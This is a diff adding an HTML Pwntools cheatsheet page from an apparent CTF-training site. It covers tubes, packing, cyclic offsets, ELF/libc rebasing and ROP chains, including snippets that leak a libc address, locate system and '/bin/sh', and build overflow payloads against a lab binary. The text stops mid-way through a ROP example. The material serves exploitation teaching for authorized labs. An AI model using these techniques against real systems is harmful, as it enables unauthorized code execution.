@@ -1,0 +1,703 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="description" content="Tubes, packing, ELF rebasing, ROP, format strings, signal frames, cores, and process startup.">
+  <meta name="generator" content="site/build.py">
+  <title>Pwntools cheatsheet · Pwnology</title>
+  <script>
+    (() => {
+      try {
+        const saved = localStorage.getItem('pwn-theme');
+        const theme = saved || (matchMedia('(prefers-color-scheme: dark)').matches ? 'dark' : 'light');
+        document.documentElement.dataset.theme = theme;
+      } catch { document.documentElement.dataset.theme = 'light'; }
+    })();
+  </script>
+  <link rel="stylesheet" href="assets/style.css">
+  <script defer src="assets/site.js"></script>
+</head>
+<body>
+  <a class="skip-link" href="#content">Skip to content</a>
+  <header class="topbar">
+    <a class="brand" href="index.html" aria-label="Pwnology home">
+      <span class="brand-mark" aria-hidden="true">&lt;*&gt;</span>
+      <span>pwn<span class="brand-accent">ology</span></span>
+    </a>
+    <span class="offline-badge"><span aria-hidden="true"></span> Offline-ready</span>
+    <button class="theme-toggle" type="button" aria-label="Switch to dark theme" aria-pressed="false" title="Toggle color theme">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><path d="M20.2 15.3A8.5 8.5 0 0 1 8.7 3.8 8.5 8.5 0 1 0 20.2 15.3Z"/></svg>
+      <span class="theme-label">Dark</span>
+    </button>
+    <button class="nav-toggle" type="button" aria-controls="sidebar" aria-expanded="false">Browse</button>
+  </header>
+  <div class="shell">
+    <aside class="sidebar" id="sidebar" aria-label="Tutorial navigation">
+      <label class="nav-filter-label" for="nav-filter">Find a page</label>
+      <input class="nav-filter" id="nav-filter" type="search" placeholder="Filter topics…" autocomplete="off">
+      <nav><section class="nav-group"><h2>Start here</h2><a class="nav-link" href="index.html"><span>Pwnology</span></a></section><section class="nav-group"><h2>Chapters</h2><a class="nav-link" href="foundations.html"><span>Binary foundations</span></a><a class="nav-link" href="stack.html"><span>Stack corruption &amp; ROP</span></a><a class="nav-link" href="format-string.html"><span>Format strings</span></a><a class="nav-link" href="heap.html"><span>Heap exploitation</span></a><a class="nav-link" href="advanced.html"><span>SROP &amp; seccomp</span></a></section><section class="nav-group"><h2>Practice</h2><a class="nav-link" href="workshop.html"><span>Interactive workshop</span></a></section><section class="nav-group"><h2>Field guides</h2><a class="nav-link" href="tips-tricks.html"><span>Practical tips &amp; tricks</span></a><a class="nav-link" href="x86-on-arm.html"><span>x86 pwn on ARM Linux</span></a></section><section class="nav-group"><h2>Reference</h2><a class="nav-link active" href="pwntools.html" aria-current="page"><span>Pwntools cheatsheet</span></a><a class="nav-link" href="pwndbg.html"><span>Pwndbg cheatsheet</span></a></section></nav>
+      <div class="sidebar-note"><strong>Learn by doing.</strong><br>Seven local labs. Every exploit asserted.</div>
+    </aside>
+    <main class="content" id="content">
+      <div class="page-meta">
+        <span>Reference</span>
+        <a class="markdown-source" href="https://github.com/gr4phite/pwnology/blob/main/cheatsheets/pwntools.md">View Markdown <span aria-hidden="true">↗</span></a>
+      </div>
+      <header class="page-header">
+        <h1>Pwntools cheatsheet</h1>
+        <p>Tubes, packing, ELF rebasing, ROP, format strings, signal frames, cores, and process startup.</p>
+      </header>
+      <article class="markdown-body">
+<p>For authorized local CTF targets and explicitly authorized lab services. All tube payloads and received data are <code>bytes</code>, not <code>str</code>.</p>
+<div class="highlight"><pre><span></span><code><span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
+</code></pre></div>
+
+<h2 id="context-architecture-and-logging">Context, architecture, and logging<a class="headerlink" href="#context-architecture-and-logging" title="Permanent link">&para;</a></h2>
+<div class="highlight"><pre><span></span><code><span class="n">elf</span> <span class="o">=</span> <span class="n">context</span><span class="o">.</span><span class="n">binary</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s1">&#39;./vuln&#39;</span><span class="p">,</span> <span class="n">checksec</span><span class="o">=</span><span class="kc">False</span><span class="p">)</span>  <span class="c1"># also sets arch/bits/endian</span>
+
+<span class="n">context</span><span class="o">.</span><span class="n">clear</span><span class="p">(</span><span class="n">arch</span><span class="o">=</span><span class="s1">&#39;amd64&#39;</span><span class="p">,</span> <span class="n">os</span><span class="o">=</span><span class="s1">&#39;linux&#39;</span><span class="p">,</span> <span class="n">endian</span><span class="o">=</span><span class="s1">&#39;little&#39;</span><span class="p">)</span>
+<span class="n">context</span><span class="o">.</span><span class="n">bits</span> <span class="o">=</span> <span class="mi">64</span>                 <span class="c1"># normally inferred from context.binary</span>
+<span class="n">context</span><span class="o">.</span><span class="n">log_level</span> <span class="o">=</span> <span class="s1">&#39;info&#39;</span>        <span class="c1"># error, warning, info, debug</span>
+<span class="n">context</span><span class="o">.</span><span class="n">timeout</span> <span class="o">=</span> <span class="mi">2</span>               <span class="c1"># default tube timeout in seconds</span>
+
+<span class="n">log</span><span class="o">.</span><span class="n">info</span><span class="p">(</span><span class="sa">f</span><span class="s1">&#39;entry: </span><span class="si">{</span><span class="n">elf</span><span class="o">.</span><span class="n">entry</span><span class="si">:</span><span class="s1">#x</span><span class="si">}</span><span class="s1">&#39;</span><span class="p">)</span>
+<span class="n">log</span><span class="o">.</span><span class="n">success</span><span class="p">(</span><span class="sa">f</span><span class="s1">&#39;libc base: </span><span class="si">{</span><span class="n">libc</span><span class="o">.</span><span class="n">address</span><span class="si">:</span><span class="s1">#x</span><span class="si">}</span><span class="s1">&#39;</span><span class="p">)</span>
+<span class="n">log</span><span class="o">.</span><span class="n">debug</span><span class="p">(</span><span class="sa">f</span><span class="s1">&#39;sending </span><span class="si">{</span><span class="nb">len</span><span class="p">(</span><span class="n">payload</span><span class="p">)</span><span class="si">}</span><span class="s1"> bytes&#39;</span><span class="p">)</span>
+</code></pre></div>
+
+<table>
+<thead>
+<tr>
+<th>Setting</th>
+<th>Common values / effect</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>context.arch</code></td>
+<td><code>'amd64'</code>, <code>'i386'</code>; controls registers, assembly, ROP, and default packing width</td>
+</tr>
+<tr>
+<td><code>context.bits</code></td>
+<td><code>64</code> or <code>32</code>; normally set by <code>context.binary</code></td>
+</tr>
+<tr>
+<td><code>context.endian</code></td>
+<td><code>'little'</code> or <code>'big'</code>; controls integer packing and unpacking</td>
+</tr>
+<tr>
+<td><code>context.os</code></td>
+<td><code>'linux'</code> for these labs</td>
+</tr>
+<tr>
+<td><code>context.log_level</code></td>
+<td>Set to <code>'debug'</code> to show tube traffic; avoid logging secrets outside labs</td>
+</tr>
+<tr>
+<td><code>context.terminal</code></td>
+<td>Terminal command used by GDB helpers, e.g. <code>['tmux', 'splitw', '-h']</code></td>
+</tr>
+</tbody>
+</table>
+<p>Set explicit architecture when there is no ELF. Prefer <code>p64</code>/<code>u64</code> or <code>word_size=64</code> in scripts that must not depend on ambient context.</p>
+<h2 id="starting-targets">Starting targets<a class="headerlink" href="#starting-targets" title="Permanent link">&para;</a></h2>
+<div class="highlight"><pre><span></span><code><span class="c1"># Local process; argv[0] is the executable path.</span>
+<span class="n">io</span> <span class="o">=</span> <span class="n">process</span><span class="p">([</span><span class="n">elf</span><span class="o">.</span><span class="n">path</span><span class="p">])</span>
+<span class="n">io</span> <span class="o">=</span> <span class="n">process</span><span class="p">([</span><span class="n">elf</span><span class="o">.</span><span class="n">path</span><span class="p">,</span> <span class="s1">&#39;argument1&#39;</span><span class="p">],</span> <span class="n">cwd</span><span class="o">=</span><span class="s1">&#39;/tmp&#39;</span><span class="p">,</span> <span class="n">env</span><span class="o">=</span><span class="p">{</span><span class="o">**</span><span class="n">os</span><span class="o">.</span><span class="n">environ</span><span class="p">,</span> <span class="s1">&#39;FOO&#39;</span><span class="p">:</span> <span class="s1">&#39;bar&#39;</span><span class="p">})</span>
+
+<span class="c1"># Force a supplied libc for a compatible local lab binary/loader.</span>
+<span class="n">io</span> <span class="o">=</span> <span class="n">process</span><span class="p">([</span><span class="n">elf</span><span class="o">.</span><span class="n">path</span><span class="p">],</span> <span class="n">env</span><span class="o">=</span><span class="p">{</span><span class="o">**</span><span class="n">os</span><span class="o">.</span><span class="n">environ</span><span class="p">,</span> <span class="s1">&#39;LD_PRELOAD&#39;</span><span class="p">:</span> <span class="n">libc</span><span class="o">.</span><span class="n">path</span><span class="p">})</span>
+
+<span class="c1"># Explicitly authorized TCP lab service.</span>
+<span class="n">io</span> <span class="o">=</span> <span class="n">remote</span><span class="p">(</span><span class="s1">&#39;127.0.0.1&#39;</span><span class="p">,</span> <span class="mi">31337</span><span class="p">)</span>
+<span class="n">io</span> <span class="o">=</span> <span class="n">remote</span><span class="p">(</span><span class="s1">&#39;localhost&#39;</span><span class="p">,</span> <span class="mi">31337</span><span class="p">,</span> <span class="n">ssl</span><span class="o">=</span><span class="kc">True</span><span class="p">)</span>  <span class="c1"># only if the lab serves TLS</span>
+</code></pre></div>
+
+<p>Use <code>import os</code> when constructing <code>env</code> as above. <code>process(..., aslr=False)</code> requests ASLR disablement for the child; <code>aslr=True</code> leaves it enabled. Do not confuse this switch with the remote system's ASLR state.</p>
+<h3 id="gdb">GDB<a class="headerlink" href="#gdb" title="Permanent link">&para;</a></h3>
+<div class="highlight"><pre><span></span><code><span class="c1"># Start a local process under GDB through gdbserver.</span>
+<span class="n">io</span> <span class="o">=</span> <span class="n">gdb</span><span class="o">.</span><span class="n">debug</span><span class="p">([</span><span class="n">elf</span><span class="o">.</span><span class="n">path</span><span class="p">],</span> <span class="n">gdbscript</span><span class="o">=</span><span class="s1">&#39;&#39;&#39;</span>
+<span class="s1">set pagination off</span>
+<span class="s1">break main</span>
+<span class="s1">continue</span>
+<span class="s1">&#39;&#39;&#39;</span><span class="p">)</span>
+
+<span class="c1"># Alternatively, start normally and attach a separate debugger.</span>
+<span class="n">io</span> <span class="o">=</span> <span class="n">process</span><span class="p">([</span><span class="n">elf</span><span class="o">.</span><span class="n">path</span><span class="p">])</span>
+<span class="n">gdb</span><span class="o">.</span><span class="n">attach</span><span class="p">(</span><span class="n">io</span><span class="p">,</span> <span class="n">exe</span><span class="o">=</span><span class="n">elf</span><span class="o">.</span><span class="n">path</span><span class="p">,</span> <span class="n">gdbscript</span><span class="o">=</span><span class="s1">&#39;&#39;&#39;</span>
+<span class="s1">set pagination off</span>
+<span class="s1">break main</span>
+<span class="s1">continue</span>
+<span class="s1">&#39;&#39;&#39;</span><span class="p">)</span>
+</code></pre></div>
+
+<ul>
+<li><code>gdb.debug(...)</code> <strong>creates</strong> the debugged process and returns its tube; use it in <code>start()</code> when <code>args.GDB</code> is set.</li>
+<li><code>gdb.attach(io, ...)</code> <strong>attaches</strong> to an existing process; <code>io</code> remains the original tube. It is not a replacement for <code>remote()</code>.</li>
+<li>Both require working local GDB/ptrace permissions and a usable terminal. <code>gdb.attach</code> may stop the target while GDB starts; add breakpoints before <code>continue</code>.</li>
+</ul>
+<h2 id="tube-io">Tube I/O<a class="headerlink" href="#tube-io" title="Permanent link">&para;</a></h2>
+<table>
+<thead>
+<tr>
+<th>Operation</th>
+<th>Behavior</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>io.send(data)</code></td>
+<td>Send bytes exactly; no newline added</td>
+</tr>
+<tr>
+<td><code>io.sendline(data)</code></td>
+<td>Send bytes plus <code>b'\n'</code></td>
+</tr>
+<tr>
+<td><code>io.sendafter(delim, data)</code></td>
+<td>Receive through <code>delim</code>, then send</td>
+</tr>
+<tr>
+<td><code>io.sendlineafter(delim, data)</code></td>
+<td>Receive through <code>delim</code>, then send a line</td>
+</tr>
+<tr>
+<td><code>io.recv(n=4096, timeout=...)</code></td>
+<td>Receive up to <code>n</code> bytes</td>
+</tr>
+<tr>
+<td><code>io.recvn(n)</code></td>
+<td>Receive exactly <code>n</code> bytes; EOF before completion raises <code>EOFError</code></td>
+</tr>
+<tr>
+<td><code>io.recvuntil(delim, drop=False)</code></td>
+<td>Receive through delimiter; <code>drop=True</code> removes it</td>
+</tr>
+<tr>
+<td><code>io.recvline(keepends=True)</code></td>
+<td>Receive one line; set <code>keepends=False</code> to strip the ending</td>
+</tr>
+<tr>
+<td><code>io.recvlines(n)</code></td>
+<td>Receive <code>n</code> lines as a list</td>
+</tr>
+<tr>
+<td><code>io.recvregex(regex)</code></td>
+<td>Receive through a byte-regex match</td>
+</tr>
+<tr>
+<td><code>io.recvrepeat(timeout=...)</code></td>
+<td>Receive until no more data arrives before the timeout</td>
+</tr>
+<tr>
+<td><code>io.recvall()</code></td>
+<td>Receive until EOF, then close the tube</td>
+</tr>
+<tr>
+<td><code>io.clean(timeout=0.05)</code></td>
+<td>Drain and return currently available output</td>
+</tr>
+<tr>
+<td><code>io.unrecv(data)</code></td>
+<td>Put bytes back at the front of the receive buffer</td>
+</tr>
+<tr>
+<td><code>io.interactive()</code></td>
+<td>Connect the tube to the terminal for a shell or flag</td>
+</tr>
+<tr>
+<td><code>io.close()</code></td>
+<td>Close the tube</td>
+</tr>
+</tbody>
+</table>
+<div class="highlight"><pre><span></span><code><span class="n">io</span><span class="o">.</span><span class="n">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;name: &#39;</span><span class="p">,</span> <span class="sa">b</span><span class="s1">&#39;pwner&#39;</span><span class="p">)</span>
+<span class="n">banner</span> <span class="o">=</span> <span class="n">io</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;choice: &#39;</span><span class="p">)</span>
+<span class="n">line</span> <span class="o">=</span> <span class="n">io</span><span class="o">.</span><span class="n">recvline</span><span class="p">(</span><span class="n">keepends</span><span class="o">=</span><span class="kc">False</span><span class="p">)</span>
+<span class="n">raw8</span> <span class="o">=</span> <span class="n">io</span><span class="o">.</span><span class="n">recvn</span><span class="p">(</span><span class="mi">8</span><span class="p">)</span>
+<span class="n">io</span><span class="o">.</span><span class="n">timeout</span> <span class="o">=</span> <span class="mf">0.5</span>
+</code></pre></div>
+
+<p><code>sendafter</code>/<code>sendlineafter</code> consume the prompt. Synchronize on the actual protocol rather than sleeping. Avoid <code>sendline</code> for line-oriented input when the payload itself contains a newline byte; use <code>send</code> if the target expects an exact length instead.</p>
+<h3 id="parsing-leaks-and-numbers">Parsing leaks and numbers<a class="headerlink" href="#parsing-leaks-and-numbers" title="Permanent link">&para;</a></h3>
+<div class="highlight"><pre><span></span><code><span class="c1"># Decimal or 0x-prefixed text.</span>
+<span class="n">value</span> <span class="o">=</span> <span class="nb">int</span><span class="p">(</span><span class="n">io</span><span class="o">.</span><span class="n">recvline</span><span class="p">()</span><span class="o">.</span><span class="n">strip</span><span class="p">(),</span> <span class="mi">0</span><span class="p">)</span>
+
+<span class="c1"># Fixed-width little-endian pointer.</span>
+<span class="n">address</span> <span class="o">=</span> <span class="n">u64</span><span class="p">(</span><span class="n">io</span><span class="o">.</span><span class="n">recvn</span><span class="p">(</span><span class="mi">8</span><span class="p">))</span>
+
+<span class="c1"># Common six-byte x86-64 userspace pointer leak; zero-extend explicitly.</span>
+<span class="n">address</span> <span class="o">=</span> <span class="n">u64</span><span class="p">(</span><span class="n">io</span><span class="o">.</span><span class="n">recvn</span><span class="p">(</span><span class="mi">6</span><span class="p">)</span><span class="o">.</span><span class="n">ljust</span><span class="p">(</span><span class="mi">8</span><span class="p">,</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\x00</span><span class="s1">&#39;</span><span class="p">))</span>
+
+<span class="c1"># Hex helpers.</span>
+<span class="n">blob</span> <span class="o">=</span> <span class="n">unhex</span><span class="p">(</span><span class="s1">&#39;414243&#39;</span><span class="p">)</span>       <span class="c1"># b&#39;ABC&#39;</span>
+<span class="n">text</span> <span class="o">=</span> <span class="n">enhex</span><span class="p">(</span><span class="n">blob</span><span class="p">)</span>            <span class="c1"># &#39;414243&#39;</span>
+</code></pre></div>
+
+<p>Do not decode binary pointers as UTF-8. Do not use <code>int.from_bytes</code> on a textual hex leak; parse textual leaks with <code>int(..., 16)</code> and fixed binary leaks with <code>u32</code>/<code>u64</code>.</p>
+<h2 id="packing-and-layout">Packing and layout<a class="headerlink" href="#packing-and-layout" title="Permanent link">&para;</a></h2>
+<table>
+<thead>
+<tr>
+<th>Function</th>
+<th>Result</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>p8/p16/p32/p64(n)</code></td>
+<td>Integer packed to exactly 1/2/4/8 bytes using context endianness</td>
+</tr>
+<tr>
+<td><code>u8/u16/u32/u64(data)</code></td>
+<td>Exact-width bytes unpacked to an integer</td>
+</tr>
+<tr>
+<td><code>pack(n, word_size=64, endianness='little', sign=False)</code></td>
+<td>Configurable integer packing</td>
+</tr>
+<tr>
+<td><code>unpack(data, word_size=64, endianness='little', sign=False)</code></td>
+<td>Configurable integer unpacking</td>
+</tr>
+<tr>
+<td><code>flat(*values)</code></td>
+<td>Recursively pack integers and concatenate byte strings</td>
+</tr>
+<tr>
+<td><code>fit(mapping, filler=cyclic)</code></td>
+<td>Offset-addressed layout using a cyclic filler by default</td>
+</tr>
+<tr>
+<td><code>xor(data, key)</code></td>
+<td>XOR bytes with a byte/integer key (returns bytes)</td>
+</tr>
+</tbody>
+</table>
+<div class="highlight"><pre><span></span><code><span class="n">payload</span> <span class="o">=</span> <span class="n">flat</span><span class="p">(</span>
+    <span class="sa">b</span><span class="s1">&#39;A&#39;</span> <span class="o">*</span> <span class="mi">16</span><span class="p">,</span>
+    <span class="mh">0xdeadbeef</span><span class="p">,</span>                 <span class="c1"># packed at context.word_size</span>
+    <span class="n">p64</span><span class="p">(</span><span class="mh">0x401234</span><span class="p">),</span>              <span class="c1"># always eight bytes</span>
+<span class="p">)</span>
+
+<span class="c1"># Dictionary keys are byte offsets, not list indices.</span>
+<span class="n">payload</span> <span class="o">=</span> <span class="n">flat</span><span class="p">({</span>
+    <span class="mi">0</span><span class="p">:</span>  <span class="sa">b</span><span class="s1">&#39;header&#39;</span><span class="p">,</span>
+    <span class="mi">16</span><span class="p">:</span> <span class="n">p64</span><span class="p">(</span><span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">win</span><span class="p">),</span>
+<span class="p">},</span> <span class="n">filler</span><span class="o">=</span><span class="sa">b</span><span class="s1">&#39;A&#39;</span><span class="p">,</span> <span class="n">length</span><span class="o">=</span><span class="mi">64</span><span class="p">)</span>
+
+<span class="c1"># fit is convenient when unmatched space should be a cyclic pattern.</span>
+<span class="n">payload</span> <span class="o">=</span> <span class="n">fit</span><span class="p">({</span><span class="mi">40</span><span class="p">:</span> <span class="n">p64</span><span class="p">(</span><span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">win</span><span class="p">)})</span>
+</code></pre></div>
+
+<p><code>flat</code> uses a de Bruijn filler by default; specify <code>filler=b'A'</code> when deterministic padding matters. Overlapping explicit pieces or negative offsets are errors. Integers use context width unless pre-packed.</p>
+<h2 id="cyclic-patterns">Cyclic patterns<a class="headerlink" href="#cyclic-patterns" title="Permanent link">&para;</a></h2>
+<div class="highlight"><pre><span></span><code><span class="n">pattern</span> <span class="o">=</span> <span class="n">cyclic</span><span class="p">(</span><span class="mi">512</span><span class="p">,</span> <span class="n">n</span><span class="o">=</span><span class="mi">8</span><span class="p">)</span>       <span class="c1"># n = unique substring size in bytes</span>
+<span class="n">io</span><span class="o">.</span><span class="n">send</span><span class="p">(</span><span class="n">pattern</span><span class="p">)</span>
+
+<span class="n">offset</span> <span class="o">=</span> <span class="n">cyclic_find</span><span class="p">(</span><span class="n">p64</span><span class="p">(</span><span class="mh">0x6261616261616162</span><span class="p">),</span> <span class="n">n</span><span class="o">=</span><span class="mi">8</span><span class="p">)</span>
+<span class="c1"># Also accepts an integer, but bytes make crash-byte semantics explicit.</span>
+<span class="n">offset</span> <span class="o">=</span> <span class="n">cyclic_find</span><span class="p">(</span><span class="n">core</span><span class="o">.</span><span class="n">read</span><span class="p">(</span><span class="n">core</span><span class="o">.</span><span class="n">rsp</span><span class="p">,</span> <span class="mi">8</span><span class="p">),</span> <span class="n">n</span><span class="o">=</span><span class="mi">8</span><span class="p">)</span>
+</code></pre></div>
+
+<p>Use <code>n=4</code> for classic i386 and normally <code>n=8</code> for amd64. For a saved return-address overwrite, read the would-be return address from the stack at the crash; <code>core.rip</code> may instead be a <code>ret</code> gadget or a noncanonical fault address.</p>
+<h2 id="elf-symbols-gotplt-and-bases">ELF symbols, GOT/PLT, and bases<a class="headerlink" href="#elf-symbols-gotplt-and-bases" title="Permanent link">&para;</a></h2>
+<div class="highlight"><pre><span></span><code><span class="n">elf</span>  <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s1">&#39;./vuln&#39;</span><span class="p">,</span> <span class="n">checksec</span><span class="o">=</span><span class="kc">False</span><span class="p">)</span>
+<span class="n">libc</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s1">&#39;./libc.so.6&#39;</span><span class="p">,</span> <span class="n">checksec</span><span class="o">=</span><span class="kc">False</span><span class="p">)</span>
+
+<span class="n">main</span>      <span class="o">=</span> <span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">main</span>          <span class="c1"># or elf.sym[&#39;main&#39;]</span>
+<span class="n">win</span>       <span class="o">=</span> <span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="p">[</span><span class="s1">&#39;win&#39;</span><span class="p">]</span>
+<span class="n">puts_got</span>  <span class="o">=</span> <span class="n">elf</span><span class="o">.</span><span class="n">got</span><span class="o">.</span><span class="n">puts</span>
+<span class="n">puts_plt</span>  <span class="o">=</span> <span class="n">elf</span><span class="o">.</span><span class="n">plt</span><span class="o">.</span><span class="n">puts</span>
+<span class="n">bss</span>       <span class="o">=</span> <span class="n">elf</span><span class="o">.</span><span class="n">bss</span><span class="p">()</span>             <span class="c1"># .bss address; elf.bss(0x100) adds an offset</span>
+<span class="n">entry</span>     <span class="o">=</span> <span class="n">elf</span><span class="o">.</span><span class="n">entry</span>
+
+<span class="c1"># Static file-backed reads and disassembly use virtual addresses.</span>
+<span class="n">code</span> <span class="o">=</span> <span class="n">elf</span><span class="o">.</span><span class="n">read</span><span class="p">(</span><span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">main</span><span class="p">,</span> <span class="mi">32</span><span class="p">)</span>
+<span class="nb">print</span><span class="p">(</span><span class="n">elf</span><span class="o">.</span><span class="n">disasm</span><span class="p">(</span><span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">main</span><span class="p">,</span> <span class="mi">32</span><span class="p">))</span>
+<span class="nb">print</span><span class="p">(</span><span class="n">elf</span><span class="o">.</span><span class="n">checksec</span><span class="p">())</span>
+</code></pre></div>
+
+<table>
+<thead>
+<tr>
+<th>Object</th>
+<th>Meaning</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>elf.sym[name]</code></td>
+<td>Defined symbol's virtual address</td>
+</tr>
+<tr>
+<td><code>elf.got[name]</code></td>
+<td>GOT slot for an imported symbol</td>
+</tr>
+<tr>
+<td><code>elf.plt[name]</code></td>
+<td>PLT stub for an imported symbol; only present imports are available</td>
+</tr>
+<tr>
+<td><code>elf.search(data)</code></td>
+<td>Generator of virtual addresses containing <code>data</code>; use <code>next(...)</code></td>
+</tr>
+<tr>
+<td><code>elf.bss(offset=0)</code></td>
+<td>Writable <code>.bss</code> virtual address plus offset</td>
+</tr>
+<tr>
+<td><code>elf.address</code></td>
+<td>Load base used to relocate addresses exposed by the ELF object</td>
+</tr>
+</tbody>
+</table>
+<h3 id="pie-and-libc-rebasing">PIE and libc rebasing<a class="headerlink" href="#pie-and-libc-rebasing" title="Permanent link">&para;</a></h3>
+<div class="highlight"><pre><span></span><code><span class="c1"># After leaking a PIE symbol whose original value was elf.sym.main:</span>
+<span class="n">pie_base</span> <span class="o">=</span> <span class="n">leaked_main</span> <span class="o">-</span> <span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">main</span>
+<span class="n">elf</span><span class="o">.</span><span class="n">address</span> <span class="o">=</span> <span class="n">pie_base</span>
+
+<span class="c1"># Calculate libc base before mutating libc.address.</span>
+<span class="n">libc</span><span class="o">.</span><span class="n">address</span> <span class="o">=</span> <span class="mi">0</span>
+<span class="n">libc</span><span class="o">.</span><span class="n">address</span> <span class="o">=</span> <span class="n">leaked_puts</span> <span class="o">-</span> <span class="n">libc</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">puts</span>
+<span class="n">system</span> <span class="o">=</span> <span class="n">libc</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">system</span>
+<span class="n">bin_sh</span> <span class="o">=</span> <span class="nb">next</span><span class="p">(</span><span class="n">libc</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;/bin/sh</span><span class="se">\x00</span><span class="s1">&#39;</span><span class="p">))</span>
+</code></pre></div>
+
+<p>For PIE/shared objects, unrelocated symbol values are offsets from the load base. Set <code>address</code> <strong>before</strong> constructing ROP chains or resolving <code>/bin/sh</code>. Non-PIE executable symbols already contain their fixed virtual addresses; setting <code>elf.address</code> is unnecessary.</p>
+<p>For a local running process, <code>io.libs()</code> maps loaded library paths to runtime bases. It is useful for validation, but remote exploits normally derive the base from a leak:</p>
+<div class="highlight"><pre><span></span><code><span class="n">base</span> <span class="o">=</span> <span class="n">io</span><span class="o">.</span><span class="n">libs</span><span class="p">()[</span><span class="n">libc</span><span class="o">.</span><span class="n">path</span><span class="p">]</span>  <span class="c1"># local process; path keys must match exactly</span>
+</code></pre></div>
+
+<h2 id="rop">ROP<a class="headerlink" href="#rop" title="Permanent link">&para;</a></h2>
+<div class="highlight"><pre><span></span><code><span class="n">rop</span> <span class="o">=</span> <span class="n">ROP</span><span class="p">(</span><span class="n">elf</span><span class="p">)</span>                    <span class="c1"># ROP([elf, libc]) searches several objects</span>
+<span class="n">pop_rdi</span> <span class="o">=</span> <span class="n">rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">&#39;pop rdi&#39;</span><span class="p">,</span> <span class="s1">&#39;ret&#39;</span><span class="p">])</span>
+<span class="n">ret</span> <span class="o">=</span> <span class="n">rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">&#39;ret&#39;</span><span class="p">])</span>
+<span class="k">assert</span> <span class="n">pop_rdi</span> <span class="ow">is</span> <span class="ow">not</span> <span class="kc">None</span> <span class="ow">and</span> <span class="n">ret</span> <span class="ow">is</span> <span class="ow">not</span> <span class="kc">None</span>
+
+<span class="n">rop</span><span class="o">.</span><span class="n">call</span><span class="p">(</span><span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">puts</span><span class="p">,</span> <span class="p">[</span><span class="n">elf</span><span class="o">.</span><span class="n">got</span><span class="o">.</span><span class="n">puts</span><span class="p">])</span>
+<span class="n">rop</span><span class="o">.</span><span class="n">raw</span><span class="p">(</span><span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">main</span><span class="p">)</span>             <span class="c1"># return to main after the leak</span>
+<span class="n">chain</span> <span class="o">=</span> <span class="n">rop</span><span class="o">.</span><span class="n">chain</span><span class="p">()</span>
+<span class="nb">print</span><span class="p">(</span><span class="n">rop</span><span class="o">.</span><span class="n">dump</span><span class="p">())</span>
+
+<span class="n">payload</span> <span class="o">=</span> <span class="n">flat</span><span class="p">({</span><span class="mi">72</span><span class="p">:</span> <span class="p">[</span><span class="n">ret</span><span class="o">.</span><span class="n">address</span><span class="p">,</span> <span class="n">chain</span><span class="p">]},</span> <span class="n">filler</span><span class="o">=</span><span class="sa">b</span><span class="s1">&#39;A&#39;</span><span class="p">)</span>
+</code></pre></div>
+
+<table>
+<thead>
+<tr>
+<th>API</th>
+<th>Use</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>ROP(elf)</code> / <code>ROP([elf, libc])</code></td>
+<td>Discover and cache gadgets</td>
+</tr>
+<tr>
+<td><code>rop.find_gadget(['pop rdi', 'ret'])</code></td>
+<td>Exact gadget sequence; returns a gadget or <code>None</code></td>
+</tr>
+<tr>
+<td><code>gadget.address</code></td>
+<td>Runtime-adjusted gadget address</td>
+</tr>
+<tr>
+<td><code>rop.call(func, [arg1, arg2])</code></td>
+<td>Build an ABI-aware function call</td>
+</tr>
+<tr>
+<td><code>rop.raw(address_or_bytes)</code></td>
+<td>Append a raw chain item</td>
+</tr>
+<tr>
+<td><code>rop.chain()</code></td>
+<td>Return the chain as bytes</td>
+</tr>
+<tr>
+<td><code>rop.dump()</code></td>
+<td>Human-readable chain listing</td>
+</tr>
+</tbody>
+</table>
+<p>Build <code>ROP(libc)</code> <strong>after</strong> setting <code>libc.address</code>. On amd64, <code>rop.call</code> supplies register arguments according to the ABI; a standalone <code>ret</code> is often inserted for 16-byte stack alignment before <code>system</code>. Verify alignment against the actual crash and libc rather than adding gadgets blindly.</p>
+<div class="highlight"><pre><span></span><code><span class="c1"># Stage 2 example, after libc.address has been recovered.</span>
+<span class="n">rop</span> <span class="o">=</span> <span class="n">ROP</span><span class="p">(</span><span class="n">libc</span><span class="p">)</span>
+<span class="n">ret</span> <span class="o">=</span> <span class="n">rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">&#39;ret&#39;</span><span class="p">])</span><span class="o">.</span><span class="n">address</span>
